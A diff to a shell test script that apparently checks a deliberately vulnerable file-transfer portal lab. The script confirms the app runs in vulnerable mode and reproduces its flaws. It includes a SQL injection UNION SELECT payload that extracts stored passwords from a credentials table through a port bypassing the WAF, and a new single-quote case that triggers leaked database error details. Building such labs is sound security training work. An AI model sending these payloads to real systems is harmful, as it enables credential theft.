@@ -17,17 +17,19 @@ try:
     d=json.load(sys.stdin)
 except Exception:
     sys.exit(1)
-sys.exit(0 if d.get("service")=="jusnity-transfer-portal-lab" and d.get("files_seeded")==10 else 1)' 2>/dev/null; then
+sys.exit(0 if d.get("service")=="jusnity-transfer-portal-lab" and d.get("mode")=="vulnerable" and d.get("files_seeded")==10 else 1)' 2>/dev/null; then
     READY_OK=1
     break
   fi
   sleep 1
 done
 if [ "$READY_OK" != "1" ]; then
-  echo "ERROR: jusnity-transfer-portal-lab (vulnerable-main) did not become ready on port ${WAF_PORT}" >&2
+  echo "ERROR: jusnity-transfer-portal-lab (mode=vulnerable, main) did not become ready on port ${WAF_PORT}" >&2
+  echo "LAST_READY_RESPONSE: ${RESP:-<none>}" >&2
+  echo "HINT: 別ブランチ（solution: mode=fixed）や別サービスが同じポートで動いていないか確認してください" >&2
   exit 1
 fi
-echo "READY: jusnity-transfer-portal-lab files_seeded=10"
+echo "READY: jusnity-transfer-portal-lab mode=vulnerable files_seeded=10"
 echo ""
 
 check_case() {
@@ -58,6 +60,9 @@ elif mode == "waf_403":
 elif mode == "dump_10":
     if data.get("count") != 10:
         print(f"CHECK FAILED: expected 10 dumped rows, got {data.get('count')}", file=sys.stderr); sys.exit(1)
+elif mode == "error_leak":
+    if not (data.get("error") == "sql_error" and str(data.get("detail", "")).strip()):
+        print("CHECK FAILED: expected DB error detail (sql_error + detail) in response", file=sys.stderr); sys.exit(1)
 elif mode == "union_cred":
     leaked = [it for it in data.get("items", []) if str(it.get("file_name", "")).startswith("Init-Pass-")]
     if not leaked:
@@ -81,5 +86,8 @@ check_case "[4] WAF非経由(:${DIRECT_PORT})へUNION SELECT送信 -> 相乗り�
   "http://127.0.0.1:${DIRECT_PORT}/api/v1/transfer/lookup" \
   "' UNION SELECT login_id, display_name, assigned_password, member_kind, registered_on::text FROM member_credentials -- " \
   "200" "union_cred"
+
+check_case "[5] WAF非経由(:${DIRECT_PORT})へシングルクォート1つを送信 -> 500でDBエラー詳細(例外文字列)が応答に出る" \
+  "http://127.0.0.1:${DIRECT_PORT}/api/v1/transfer/lookup" "'" "500" "error_leak"
 
 echo "ALL VULNERABILITY REPRODUCTION CHECKS PASSED"
